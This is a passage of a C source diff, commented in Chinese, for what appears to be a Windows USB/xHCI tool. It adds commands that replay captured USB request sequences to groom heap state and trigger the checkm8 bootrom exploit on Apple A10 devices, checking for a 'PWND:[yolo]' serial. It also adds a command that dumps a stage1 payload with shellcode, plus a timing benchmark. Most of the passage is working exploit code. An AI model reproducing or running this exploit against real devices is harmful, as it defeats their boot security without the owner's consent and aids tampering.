+        unsigned long caplen2 = rdreg(0x00) & 0xFF;
+        unsigned long psc_off = caplen2 + 0x400 + ((unsigned long)1 - 1) * 0x10;
+        unsigned long last = 0xFFFFFFFFUL;
+        long long ps0 = now_us();
+        while (now_us() - ps0 < 120000) {
+            unsigned long v = rdreg(psc_off);
+            if (v != last) {
+                printf("     [PS] +%lldms PORTSC=0x%08lX CCS=%lu PLS=%lu PED=%lu CSC=%lu\n",
+                       (now_us() - ps0) / 1000, v, v & 1, (v >> 5) & 0xF, (v >> 1) & 1, (v >> 17) & 1);
+                last = v;
+            }
+            udelay(500);
+        }
+    }
+}
+
+/* 命令入口：apwn13L <port> —— Linux turdusra1n 实测流程复刻；成功特征：串号变 PWND:[yolo] */
+/* Linux turdusra1n 抓包里，端口复位重枚举之后 / setup 之后 / trigger 之前的
+   标准请求序列。bootrom 的 DFU/标准请求处理会分配、释放堆块，checkm8 的堆布局
+   依赖这些请求留下的空闲链表状态，所以必须逐条复刻（dev8=setup 前，dev9=trigger 前）。 */
+static char g_enum_cc[64];   /* 枚举标准请求的完成码序列，用于对照抓包（应全为 1/13） */
+static void a13l_cc_add(unsigned long cc)
+{
+    char b[8];
+    int n = (int)strlen(g_enum_cc);
+    sprintf(b, "%lu,", cc);
+    if (n + (int)strlen(b) < (int)sizeof(g_enum_cc) - 1) strcat(g_enum_cc, b);
+}
+static void a13l_std_in(unsigned short val, unsigned short idx, unsigned short wlen)
+{
+    static unsigned char tmp[512];
+    unsigned long cc = 0;
+    if (wlen > sizeof(tmp)) wlen = sizeof(tmp);
+    do_ctrl(0x80, 6, val, idx, wlen, tmp, &cc);
+    a13l_cc_add(cc);
+}
+static void a13l_setcfg(void)
+{
+    unsigned long cc = 0;
+    do_ctrl(0x00, 9, 1, 0, 0, NULL, &cc);
+    a13l_cc_add(cc);
+}
+static void a13l_enum_pre_setup(void)
+{
+    a13l_std_in(0x0100, 0, 18);
+    a13l_std_in(0x0200, 0, 25);
+    a13l_std_in(0x0304, 0x0409, 255);
+    a13l_setcfg();
+    a13l_setcfg();
+    a13l_setcfg();
+    a13l_std_in(0x0100, 0, 18);
+    a13l_std_in(0x0304, 0x0409, 256);
+    printf("   [L-ENUM pre-setup] cc=%s\n", g_enum_cc);
+    g_enum_cc[0] = 0;
+}
+static void a13l_enum_pre_trigger(void)
+{
+    a13l_std_in(0x0100, 0, 18);
+    a13l_std_in(0x0200, 0, 9);
+    a13l_std_in(0x0200, 0, 25);
+    a13l_std_in(0x0300, 0, 255);
+    a13l_std_in(0x0303, 0x0409, 255);
+    a13l_std_in(0x0302, 0x0409, 255);
+    a13l_std_in(0x0304, 0x0409, 255);
+    a13l_setcfg();
+    a13l_std_in(0x0305, 0x0409, 255);
+    Sleep(110);              /* 抓包这里隔了 ~123ms */
+    a13l_setcfg();
+    a13l_std_in(0x0100, 0, 18);
+    a13l_std_in(0x0304, 0x0409, 256);
+    printf("   [L-ENUM pre-trigger] cc=%s\n", g_enum_cc);
+    g_enum_cc[0] = 0;
+}
+
+static int a13_pwn_l(unsigned long port)
+{
+    unsigned long die[2];
+    char ser[256];
+    const a13_chip_t *c;
+    unsigned char dd[18];
+    unsigned long cc = 0;
+    int i;
+
+    die[0] = port; die[1] = 0x103;
+    ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+    Sleep(300);
+
+    /* 复刻 Linux 抓包里设备插入后的完整请求历史（checkm8 的堆布局依赖它）：
+       kernel 枚举（0100/18, 0200/9, 0200/25）→ irecovery 打开（setcfg, 0100/18, 0304/256） */
+    {
+        static unsigned char sb[512];
+        unsigned long sc2 = 0;
+        int n, kk, i2;
+        a13l_std_in(0x0100, 0, 18);
+        a13l_std_in(0x0200, 0, 9);
+        a13l_std_in(0x0200, 0, 25);
+        a13l_setcfg();
+        a13l_std_in(0x0100, 0, 18);
+        ZeroMemory(sb, sizeof(sb));
+        do_ctrl(0x80, 6, 0x0304, 0x0409, 256, sb, &sc2);
+        ZeroMemory(ser, sizeof(ser));
+        n = sb[0]; kk = 0;
+        for (i2 = 2; i2 < n && kk < (int)sizeof(ser) - 1; i2 += 2) {
+            unsigned short ch = (unsigned short)(sb[i2] | (sb[i2 + 1] << 8));
+            ser[kk++] = (ch < 128) ? (char)ch : '?';
+        }
+        ser[kk] = 0;
+        printf("[L-PRE] enum cc=%s serial_cc=%lu len=%d\n", g_enum_cc, sc2, n);
+        g_enum_cc[0] = 0;
+    }
+    if (!ser[0]) { printf("[apwn13L] 读不到设备串号\n"); return 1; }
+    printf("[apwn13L] %s\n", ser);
+    c = a13_find_chip(ser);
+    if (!c) { printf("[apwn13L] 目前只支持 A10 (CPID:8010)\n"); return 1; }
+    if (strstr(ser, "PWND:[")) { printf("  已经是 pwned DFU\n"); return 0; }
+
+    g_a9_iser = 4;   /* A10 (8010) 的 iSerialNumber */
+
+    printf("[1/3] RESET\n");
+    if (!a13l_reset()) return 2;
+
+    Sleep(20);
+    ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+    Sleep(150);
+    a13l_enum_pre_setup();
+    printf("[2/3] SETUP\n");
+    if (!a13l_setup2(c, g_a9_iser)) return 3;
+
+    Sleep(100);
+    ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+    Sleep(150);
+    a13l_enum_pre_trigger();
+    printf("[3/3] TRIGGER\n");
+    a13l_trigger(c);
+
+    printf("等 PWND:[yolo]（最多 ~20s）\n");
+    for (i = 0; i < 40; i++) {
+        unsigned long pd[4] = {0, 0, 0, 0};
+        die[1] = 0x103;
+        ioctl(IMAG_XHCI_PORT, die, sizeof(die), pd, sizeof(pd), NULL);
+        Sleep(250);
+        ZeroMemory(ser, sizeof(ser));
+        read_serial(ser, sizeof(ser));
+        printf("  wait[%2d] stg=%lu sc=%lu: %s\n", i + 1, pd[0], pd[2], ser[0] ? ser : "(空)");
+        if (strstr(ser, "PWND:[")) { printf("  OK: %s\n", ser + (strstr(ser, "PWND:[") - ser)); return 0; }
+        if (strstr(ser, "SDOM:")) { printf("  回到 iBoot 恢复：trigger 未生效\n"); return 7; }
+        Sleep(300);
+    }
+    printf("  未出现 PWND\n");
     return 7;
 }
 
@@ -5818,6 +6255,14 @@ int main(int argc, char **argv)
         return apwn(strtoul(argv[2], NULL, 0));
     }
 
+    /* apwn13L <port>：Linux turdusra1n -D 实测流程复刻（A10，目标串号 PWND:[yolo]） */
+    if (argc > 2 && strcmp(argv[1], "apwn13L") == 0) {
+        return a13_pwn_l(strtoul(argv[2], NULL, 0));
+    }
+    /* apwn13r <port>：ra1npoc 原版 setupStage/triggerStage 流程（A10） */
+    if (argc > 2 && strcmp(argv[1], "apwn13r") == 0) {
+        return a13_pwn_r(strtoul(argv[2], NULL, 0));
+    }
     /* apwn13 <port>：checkra1n/ra1npoc 风格 A10，期望串号变 YOLO:checkra1n */
     if (argc > 2 && strcmp(argv[1], "apwn13") == 0) {
         return a13_pwn(strtoul(argv[2], NULL, 0));
@@ -5825,11 +6270,11 @@ int main(int argc, char **argv)
 
     /* a13dump <file>：导出 apwn13 的 stage1（0x600 链 + t8010 shellcode），离线核对布局 */
     if (argc > 2 && strcmp(argv[1], "a13dump") == 0) {
-        static unsigned char d13[0x600 + sizeof(g_yolo_t8010)];
+        static unsigned char d13[0x600 + 0x1000];
         size_t n13;
         FILE *f13 = fopen(argv[2], "wb");
         if (!f13) { printf("cannot open %s\n", argv[2]); return 1; }
-        n13 = a13_build_stage1(&g_a13_chips[0], d13);
+        n13 = a13_build_stage1(a13_chip_variant(&g_a13_chips[0]), d13);
         fwrite(d13, 1, n13, f13);
         fclose(f13);
         printf("wrote %u bytes to %s\n", (unsigned)n13, argv[2]);
@@ -7322,6 +7767,38 @@ int main(int argc, char **argv)
         }
         printf("RESULT %d\n", found);
         return found > 0 ? 0 : 1;
+    }
+
+    if (argc > 1 && strcmp(argv[1], "bench") == 0) {
+        unsigned long cc = 0;
+        unsigned char b[64];
+        long long t0;
+        int i, n = 200;
+        t0 = now_us();
+        for (i = 0; i < n; i++) rdreg(0x00);
+        printf("rdreg %.1f us/op\n", (double)(now_us() - t0) / n);
+        ZeroMemory(b, sizeof(b));
+        t0 = now_us();
+        for (i = 0; i < n; i++) { do_ctrl(0x80, 6, 0x0100, 0, 18, b, &cc); }
+        printf("GETDESC18 %.1f us/op cc=%lu bLen=%u\n", (double)(now_us() - t0) / n, cc, b[0]);
+        if (argc > 2 && strcmp(argv[2], "stall") == 0) {
+            unsigned long st0[3] = {0,0,0}, st1[3] = {0,0,0}, gg = 0; DWORD gotb = 0;
+            DeviceIoControl(h, IMAG_XHCI_STATS, NULL, 0, st0, sizeof(st0), &gotb, NULL);
+            t0 = now_us();
+            for (i = 0; i < 20; i++) { do_ctrl(0x80, 6, 0x9900, 0, 8, b, &cc); }
+            printf("STALL_x20 avg %.1f us/op cc=%lu\n", (double)(now_us() - t0) / 20, cc);
+            DeviceIoControl(h, IMAG_XHCI_STATS, NULL, 0, st1, sizeof(st1), &gotb, NULL);
+            printf("stats delta: restart_ok=%lu fail=%lu stopfail=%lu\n",
+                   st1[0]-st0[0], st1[1]-st0[1], st1[2]-st0[2]);
+            (void)gg;
+        }
+        {
+            unsigned long die[2]; die[0] = 1; die[1] = 0x103;
+            t0 = now_us();
+            ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+            printf("0x103 %lld us\n", now_us() - t0);
+        }
+        return 0;
     }
 
     if (argc > 1 && strcmp(argv[1], "ports") == 0) {
